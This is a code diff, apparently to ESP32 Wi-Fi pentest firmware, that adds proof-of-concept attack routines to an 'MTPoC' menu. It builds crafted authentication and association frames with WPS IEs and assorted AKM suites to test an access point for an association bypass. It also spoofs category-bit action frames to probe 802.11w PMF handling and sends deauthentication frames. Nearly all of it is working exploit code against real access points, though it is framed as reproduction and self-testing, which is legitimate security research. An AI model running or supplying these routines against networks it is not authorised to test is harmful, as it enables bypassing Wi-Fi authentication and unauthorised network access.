@@ -50,6 +50,8 @@ const uint8_t WSC_SHORT[] = {
     0x00, 0x01, 0x10, 0x10, 0x3a, 0x00, 0x01, 0x01,
 };
 
+const uint8_t WSC_MIN[] = {0xdd, 0x04, 0x00, 0x50, 0xf2, 0x04};
+
 const uint8_t WSC_LONG[] = {
     0xdd, 0x1d, 0x00, 0x50, 0xf2, 0x04, 0x10, 0x4a,
     0x00, 0x01, 0x10, 0x10, 0x3a, 0x00, 0x01, 0x00,
@@ -135,6 +137,23 @@ struct BeaconStamp {
 DonorM1 g_donor;
 BeaconStamp g_beacon;
 
+// RSN element parsed out of the target's beacon: which AKM suites it offers and
+// whether 802.11w PMF is capable/required. Decides which mtpoc paths can exist
+// on this AP at all (PoC 02 SAE-via-WPS, PoC 03 stale SAE, PoC 09 PMF cat bit).
+struct BeaconRsn {
+    volatile bool seen = false;
+    bool rsnSeen = false;
+    bool wpaSeen = false;
+    bool pmfCapable = false;
+    bool pmfRequired = false;
+    uint8_t akms[8] = {};
+    uint8_t akmCount = 0;
+};
+BeaconRsn g_beaconRsn;
+
+// A protected action frame the AP sent to our station (PoC 09 detection).
+volatile bool g_pmfReplySeen = false;
+
 constexpr size_t PROT_RING_SIZE = 10;
 constexpr size_t PROT_FRAME_MAX = 400;
 volatile uint8_t g_protBuf[PROT_RING_SIZE][PROT_FRAME_MAX];
@@ -188,7 +207,46 @@ void rxCallback(void *buf, wifi_promiscuous_pkt_type_t type) {
         memcpy((void *)g_beacon.tsf, frame + 24, 8);
         g_beacon.atUs = esp_timer_get_time();
         g_beacon.seen = true;
+        // Walk tagged parameters for the RSN element (and WPA vendor marker).
+        g_beaconRsn.rsnSeen = g_beaconRsn.wpaSeen = false;
+        g_beaconRsn.pmfCapable = g_beaconRsn.pmfRequired = false;
+        g_beaconRsn.akmCount = 0;
+        const uint8_t *p = frame + 36, *end = frame + len;
+        while (p + 2 <= end) {
+            uint8_t tag = p[0], tlen = p[1];
+            if (p + 2 + tlen > end) break;
+            const uint8_t *b = p + 2;
+            if (tag == 0x30 && tlen >= 18 && !g_beaconRsn.rsnSeen) {
+                g_beaconRsn.rsnSeen = true;
+                uint16_t pcnt = b[6] | (b[7] << 8);
+                size_t off = 8 + 4 * (size_t)pcnt;
+                if (off + 2 <= (size_t)tlen) {
+                    uint16_t acnt = b[off] | (b[off + 1] << 8);
+                    off += 2;
+                    for (uint16_t i = 0; i < acnt && off + 4 <= (size_t)tlen && g_beaconRsn.akmCount < 8;
+                         i++, off += 4) {
+                        if (b[off] == 0x00 && b[off + 1] == 0x0f && b[off + 2] == 0xac)
+                            g_beaconRsn.akms[g_beaconRsn.akmCount++] = b[off + 3];
+                    }
+                    if (off + 2 <= (size_t)tlen) {
+                        uint16_t caps = b[off] | (b[off + 1] << 8);
+                        g_beaconRsn.pmfCapable = (caps & 0x80) != 0;
+                        g_beaconRsn.pmfRequired = (caps & 0x40) != 0;
+                    }
+                }
+            } else if (
+                tag == 0xdd && tlen >= 4 && b[0] == 0x00 && b[1] == 0x50 && b[2] == 0xf2 && b[3] == 0x01
+            )
+                g_beaconRsn.wpaSeen = true;
+            p += 2 + tlen;
+        }
+        g_beaconRsn.seen = true;
     }
+
+    // PoC 09: protected action frame addressed to the (PMF) victim station.
+    if (type == WIFI_PKT_MGMT && frame[0] == 0xd0 && (frame[1] & 0x40) && !(frame[1] & 0x08) &&
+        memcmp(frame + 4, g_victimMac, 6) == 0)
+        g_pmfReplySeen = true;
 
     if (type == WIFI_PKT_DATA && (frame[1] & 0x02)) {
         if (!(frame[1] & 0x40)) {
@@ -535,8 +593,16 @@ String verdictFor(const std::vector<VariantResult> &results) {
         accepted[idx] = result.assocSeen && result.assocStatus == 0;
     }
 
+    // Only variant C (TAIL+WSC, no RSN element) proves the bypass: on a
+    // PSK network an assoc without RSN must be refused, accepting it means
+    // the WPS IE path skips RSN validation. Variant B accepted is normal
+    // WPA2 behaviour unless A (same RSN without WSC) was refused.
     if (accepted[3]) return "INCONCLUSIVE: unprotected association was accepted";
-    if (accepted[1] || accepted[2]) return "AFFECTED: WPS IE association bypass reproduced";
+    if (accepted[2]) return "AFFECTED: WPS IE association bypass reproduced (no-RSN assoc accepted)";
+    if (accepted[1] && !accepted[0]) return "AFFECTED: RSN assoc only accepted when WSC IE present";
+    if (accepted[1])
+        return "WEAK MATCH: WSC-carrying assoc accepted but only with an advertised RSN; "
+               "the no-RSN bypass variant was refused";
     return "NOT REPRODUCED: bypass variants were refused";
 }
 
@@ -1432,7 +1498,7 @@ bool validArpReply(const std::vector<uint8_t> &plain, const IPAddress &senderIp,
 constexpr double JIFFIES_HZ = 250.0;
 constexpr uint64_t INITIAL_JIFFIES = 0xfffedb08ULL;
 constexpr double BOOT_TO_BSS_SEC = 16.824;
-constexpr uint32_t CLOCK_WINDOW_TICKS = 15000; // +/-60 s around the beacon estimate
+constexpr uint32_t CLOCK_WINDOW_TICKS = 30000; // +/-120 s around the beacon estimate
 constexpr uint32_t SLIP_WINDOW_TICKS = 400;    // reduced window for the one-slip clock pass
 constexpr int PREDICT_WINDOW = 40;             // ticks either side of a phase centre
 constexpr int PHASES = 5;
@@ -1874,6 +1940,315 @@ void runZeroPmkTest(const TargetInfo &target) {
     showSelfTestReport("MTPoC zero-PMK", report);
 }
 
+// ---- probe matrix: which assoc paths the WSC-IE bypass opens ----
+
+String akmName(uint8_t a) {
+    switch (a) {
+        case 1: return "802.1X";
+        case 2: return "PSK";
+        case 3: return "FT-802.1X";
+        case 4: return "FT-PSK";
+        case 5: return "802.1X-SHA256";
+        case 6: return "PSK-SHA256";
+        case 8: return "SAE";
+        case 9: return "FT-SAE";
+        case 11: return "802.1X-SuiteB";
+        case 12: return "802.1X-SuiteB192";
+        case 13: return "FT-802.1X-SHA384";
+        case 14: return "FILS-SHA256";
+        case 15: return "FILS-SHA384";
+        case 16: return "FT-FILS-SHA256";
+        case 17: return "FT-FILS-SHA384";
+        case 18: return "OWE";
+        case 24: return "SAE-EXT-KEY";
+        default: return "AKM" + String(a);
+    }
+}
+
+struct MatrixRow {
+    String label;
+    String outcome;
+};
+
+// auth + assoc for a caller-supplied IE blob on one scratch station.
+void probeAssocRow(
+    const TargetInfo &target, const std::vector<uint8_t> &ies, const String &label, bool &aborted,
+    MatrixRow &row
+) {
+    row.label = label;
+    std::vector<uint8_t> sta = staAddress(PMK_STA_INDEX);
+    sendFrame(buildDeauth(sta, 5));
+    delay(150);
+    resetSlot(PMK_STA_INDEX);
+    // One retry on timeout: RF drops are common and would masquerade as a drop.
+    for (int retry = 0; retry < 2 && !g_rx[PMK_STA_INDEX].authSeen && !aborted; retry++) {
+        if (!sendFrame(buildAuth(sta))) break;
+        waitFor(g_rx[PMK_STA_INDEX].authSeen, 1000, aborted);
+    }
+    if (!g_rx[PMK_STA_INDEX].authSeen) {
+        row.outcome = aborted ? "aborted" : "auth timeout";
+        return;
+    }
+    if (g_rx[PMK_STA_INDEX].authStatus != 0) {
+        row.outcome = "auth refused " + String(g_rx[PMK_STA_INDEX].authStatus);
+        return;
+    }
+    for (int retry = 0; retry < 2 && !g_rx[PMK_STA_INDEX].assocSeen && !aborted; retry++) {
+        if (!sendFrame(buildAssocIe(sta, target.ssid, ies))) break;
+        waitFor(g_rx[PMK_STA_INDEX].assocSeen, 1500, aborted);
+    }
+    if (!g_rx[PMK_STA_INDEX].assocSeen) {
+        row.outcome = aborted ? "aborted" : "timeout";
+        return;
+    }
+    row.outcome = g_rx[PMK_STA_INDEX].assocStatus == 0
+                      ? "ACCEPTED aid=" + String(g_rx[PMK_STA_INDEX].assocAid)
+                      : "refused " + String(g_rx[PMK_STA_INDEX].assocStatus);
+}
+
+void runProbeMatrix(const TargetInfo &target) {
+    drawMainBorderWithTitle("MTPoC Matrix");
+    padprintln("SSID: " + target.ssid);
+    padprintln("Probing assoc paths...");
+    padprintln("ESC aborts");
+    Serial.println("[mtpoc] matrix: starting (WSC variants + AKM bypass map)");
+
+    if (!startRadio((uint8_t)target.channel)) {
+        displayError("Wi-Fi radio start failed", true);
+        return;
+    }
+
+    bool aborted = false;
+    g_beacon.seen = false;
+    g_beaconRsn.seen = false;
+    waitFor(g_beacon.seen, 2500, aborted);
+
+    if (g_beaconRsn.seen && g_beaconRsn.rsnSeen) {
+        String akmList;
+        for (uint8_t i = 0; i < g_beaconRsn.akmCount; i++) {
+            if (i) akmList += ",";
+            akmList += akmName(g_beaconRsn.akms[i]);
+        }
+        Serial.println("[mtpoc] beacon RSN: AKMs " + akmList + ", WPA1=" + String(g_beaconRsn.wpaSeen) +
+                       ", PMF capable=" + String(g_beaconRsn.pmfCapable) +
+                       " required=" + String(g_beaconRsn.pmfRequired));
+    } else {
+        Serial.println("[mtpoc] beacon: no RSN element" + String(g_beaconRsn.wpaSeen ? " (WPA1 only)" : ""));
+    }
+
+    std::vector<MatrixRow> rows;
+    auto row = [&](const std::vector<uint8_t> &ies, const String &label) {
+        MatrixRow r;
+        probeAssocRow(target, ies, label, aborted, r);
+        rows.push_back(r);
+        Serial.println("[mtpoc] matrix " + r.label + " -> " + r.outcome);
+        delay(150);
+    };
+
+    std::vector<uint8_t> base;
+    appendBytes(base, RSN_PSK_PMF, sizeof(RSN_PSK_PMF));
+    appendBytes(base, TAIL, sizeof(TAIL));
+
+    // WSC IE variants against the known-good PSK element, plus the real
+    // bypass shape: WSC IE present but no RSN element at all (PoC 01 variant C).
+    row(base, "RSN+TAIL no-WSC");
+    std::vector<uint8_t> v = base;
+    appendBytes(v, WSC_MIN, sizeof(WSC_MIN));
+    row(v, "RSN+WSC_MIN");
+    v = base;
+    appendBytes(v, WSC_SHORT, sizeof(WSC_SHORT));
+    row(v, "RSN+WSC_SHORT");
+    v = base;
+    appendBytes(v, WSC_LONG, sizeof(WSC_LONG));
+    row(v, "RSN+WSC_LONG");
+    v.clear();
+    appendBytes(v, TAIL, sizeof(TAIL));
+    appendBytes(v, WSC_SHORT, sizeof(WSC_SHORT));
+    row(v, "no-RSN+WSC");
+
+    // AKM bypass map: same caps (0x0080) and WSC_SHORT as the accepted variant B.
+    const uint8_t AKM_LIST[] = {2, 8, 18, 1, 4, 6, 5, 3, 9, 14, 15, 16, 24, 13};
+    for (uint8_t akm : AKM_LIST) {
+        if (aborted) break;
+        std::vector<uint8_t> rsn = buildRsn(&akm, 1, 0x0080);
+        appendBytes(rsn, TAIL, sizeof(TAIL));
+        appendBytes(rsn, WSC_SHORT, sizeof(WSC_SHORT));
+        row(rsn, akmName(akm));
+    }
+
+    // PoC 02/03 path probes: SAE variants + the multi-AKM primer element.
+    if (!aborted) {
+        const uint8_t both[] = {2, 8};
+        std::vector<uint8_t> r = buildRsn(both, 2, 0);
+        appendBytes(r, WSC_LONG, sizeof(WSC_LONG));
+        row(r, "PSK+SAE+WSC (primer)");
+        r = buildRsn(&both[1], 1, 0x00c0);
+        appendBytes(r, WSC_LONG, sizeof(WSC_LONG));
+        row(r, "SAE/PMF-req+WSC (zpmk)");
+        r = buildRsn(&both[1], 1, 0x00c0);
+        row(r, "SAE/PMF-req plain");
+    }
+
+    sendFrame(buildDeauth(staAddress(PMK_STA_INDEX), 9));
+    cleanupStations();
+    stopRadio();
+
+    // An accept is only suspicious when the AKM is not in the beacon's own
+    // list or no RSN element was sent at all; advertised AKMs are normal.
+    auto advertised = [&](const String &label) {
+        for (uint8_t i = 0; i < g_beaconRsn.akmCount; i++)
+            if (label == akmName(g_beaconRsn.akms[i])) return true;
+        return false;
+    };
+    String bypassed, normal;
+    for (const MatrixRow &r : rows) {
+        if (!r.outcome.startsWith("ACCEPTED")) continue;
+        if (r.label.startsWith("RSN") || advertised(r.label)) normal += "  " + r.label + "\n";
+        else bypassed += "  " + r.label + "\n";
+    }
+
+    String verdict;
+    if (aborted) verdict = "INCOMPLETE: aborted by user";
+    else if (bypassed.length())
+        verdict = "AFFECTED: assoc accepted without advertised AKM/RSN:\n" + bypassed +
+                  "(normal accepts: see rows)";
+    else
+        verdict = "AKM validation intact: only advertised AKMs accepted " +
+                  String(bypassed.length() ? "" : "(see WSC rows for the PoC 01 path)");
+    Serial.println("[mtpoc] MATRIX VERDICT:\n" + verdict);
+
+    String report = "Assoc probe matrix\n\n";
+    if (g_beaconRsn.seen && g_beaconRsn.rsnSeen) {
+        report += "Beacon AKMs:";
+        for (uint8_t i = 0; i < g_beaconRsn.akmCount; i++) report += " " + akmName(g_beaconRsn.akms[i]);
+        report += "\nPMF: " + String(g_beaconRsn.pmfRequired ? "required" : g_beaconRsn.pmfCapable ? "capable" : "no") +
+                  "  WPA1: " + String(g_beaconRsn.wpaSeen ? "yes" : "no") + "\n\n";
+    }
+    for (const MatrixRow &r : rows) report += r.label + ": " + r.outcome + "\n";
+    report += "\n" + verdict;
+    showSelfTestReport("MTPoC matrix", report);
+}
+
+// ---- PoC 09, self-victim form: unprotected category-bit-set action frames ----
+
+// Neighbor Report Request: Radio Measurement category (5 or 0x85), action 4,
+// SSID element with the network's own SSID - exactly as mtpoc builds it.
+std::vector<uint8_t> buildNrRequest(const std::vector<uint8_t> &sta, uint8_t category,
+                                    const String &ssid, uint16_t seq) {
+    std::vector<uint8_t> frame = mgmtHeader(0x00d0, sta, seq);
+    frame.push_back(category);
+    frame.push_back(4);
+    frame.push_back(0);
+    frame.push_back((uint8_t)ssid.length());
+    appendBytes(frame, reinterpret_cast<const uint8_t *>(ssid.c_str()), ssid.length());
+    return frame;
+}
+
+void runPmfCategoryTest(const TargetInfo &target) {
+    drawMainBorderWithTitle("MTPoC PMF CatBit");
+    padprintln("Victim: this device's own link");
+    padprintln("SSID: " + target.ssid);
+    padprintln("ESC aborts");
+    Serial.println("[mtpoc] pmf-catbit self-test: starting (PoC 09)");
+
+    bool aborted = false;
+    String verdict;
+
+    if (!startConnectedRadio()) {
+        displayError("Promiscuous mode failed", true);
+        return;
+    }
+    g_beacon.seen = false;
+    g_beaconRsn.seen = false;
+    waitFor(g_beacon.seen, 2500, aborted);
+
+    if (!g_beaconRsn.seen || !g_beaconRsn.rsnSeen || (!g_beaconRsn.pmfCapable && !g_beaconRsn.pmfRequired)) {
+        stopConnectedRadio();
+        verdict = "INCONCLUSIVE: AP does not advertise 802.11w PMF";
+        Serial.println("[mtpoc] PMF VERDICT: " + verdict);
+        showSelfTestReport("MTPoC PMF catbit", "PoC 09 needs a PMF-protected link.\n\n" + verdict + "\n");
+        return;
+    }
+    Serial.printf("[mtpoc] pmf: beacon MFPC=%d MFPR=%d\n", g_beaconRsn.pmfCapable, g_beaconRsn.pmfRequired);
+
+    // Reconnect our own station with PMF required: the only PMF client we touch.
+    String pwd = bruceConfig.getWifiPassword(target.ssid);
+    if (!pwd.length()) {
+        stopConnectedRadio();
+        verdict = "INCONCLUSIVE: no saved password for this SSID";
+        Serial.println("[mtpoc] PMF VERDICT: " + verdict);
+        showSelfTestReport("MTPoC PMF catbit", "PoC 09 needs a PMF-protected link.\n\n" + verdict + "\n");
+        return;
+    }
+    wifi_config_t cfg = {};
+    esp_wifi_get_config(WIFI_IF_STA, &cfg);
+    cfg.sta.pmf_cfg.capable = true;
+    cfg.sta.pmf_cfg.required = true;
+    esp_wifi_set_config(WIFI_IF_STA, &cfg);
+    WiFi.disconnect(false, false);
+    delay(300);
+    WiFi.begin(target.ssid.c_str(), pwd.c_str());
+    uint32_t c0 = millis();
+    while (millis() - c0 < 15000 && !WiFi.isConnected()) {
+        if (check(EscPress)) { aborted = true; break; }
+        vTaskDelay(pdMS_TO_TICKS(50));
+    }
+
+    if (!WiFi.isConnected()) {
+        stopConnectedRadio();
+        verdict = "INCONCLUSIVE: STA would not connect with PMF required";
+        Serial.println("[mtpoc] PMF VERDICT: " + verdict);
+        showSelfTestReport("MTPoC PMF catbit", "PoC 09 needs a PMF-protected link.\n\n" + verdict + "\n");
+        return;
+    }
+    Serial.println("[mtpoc] pmf: reconnected with PMF required");
+
+    // Make sure promiscuous survived the reconnect.
+    startConnectedRadio();
+    esp_wifi_get_mac(WIFI_IF_STA, g_victimMac);
+    std::vector<uint8_t> victim(g_victimMac, g_victimMac + 6);
+    g_pmfReplySeen = false;
+
+    int replies = 0;
+    for (int round = 1; round <= 3 && !aborted && replies == 0; round++) {
+        // control: plain category 5 (unprotected bit clear is itself a PMF
+        // violation; a correct AP drops it too)
+        sendFrame(buildNrRequest(victim, 0x05, target.ssid, 0x40 + round));
+        uint32_t w0 = millis();
+        while (millis() - w0 < 500) {
+            if (g_pmfReplySeen) { replies++; break; }
+            if (check(EscPress)) { aborted = true; break; }
+            vTaskDelay(pdMS_TO_TICKS(5));
+        }
+        // test: same request with the category's top bit set
+        sendFrame(buildNrRequest(victim, 0x85, target.ssid, 0x50 + round));
+        w0 = millis();
+        while (millis() - w0 < 500) {
+            if (g_pmfReplySeen) { replies++; break; }
+            if (check(EscPress)) { aborted = true; break; }
+            vTaskDelay(pdMS_TO_TICKS(5));
+        }
+        Serial.printf("[mtpoc] pmf: round %d done, protected replies=%d\n", round, replies);
+    }
+
+    stopConnectedRadio();
+
+    if (aborted) verdict = "INCOMPLETE: aborted by user";
+    else if (replies)
+        verdict = "AFFECTED: AP answered the category-bit action frame with a protected frame";
+    else
+        verdict = "NOT REPRODUCED: no protected replies to unprotected/spoofed action frames "
+                  "(if the link really was PMF, the AP dropped both correctly)";
+    Serial.println("[mtpoc] PMF VERDICT: " + verdict);
+
+    String report = "PMF category-bit self-test (mtpoc PoC 09)\n\n";
+    report += "Beacon PMF: " + String(g_beaconRsn.pmfRequired ? "required" : "capable") + "\n";
+    report += "Own STA reconnected with PMF required: yes\n";
+    report += "Protected action replies: " + String(replies) + "\n\n";
+    report += verdict + "\n";
+    showSelfTestReport("MTPoC PMF catbit", report);
+}
+
 } // namespace
 
 void mtpoc_menu() {
@@ -1890,6 +2265,8 @@ void mtpoc_menu() {
     options.push_back({"Auth Removal Self", [&]() { runAuthRemovalTest(target); }});
     options.push_back({"4Addr Removal Self", [&]() { runFourAddrRemovalTest(target); }});
     options.push_back({"Zero-PMK Probe", [&]() { runZeroPmkTest(target); }});
+    options.push_back({"Probe Matrix", [&]() { runProbeMatrix(target); }});
+    options.push_back({"PMF CatBit Self", [&]() { runPmfCategoryTest(target); }});
     options.push_back({"Refresh Target", [&]() { mtpoc_menu(); }});
     options.push_back({"Back", [&]() { returnToMenu = true; }});
     loopOptions(options, MENU_TYPE_SUBMENU, "MTPoC");
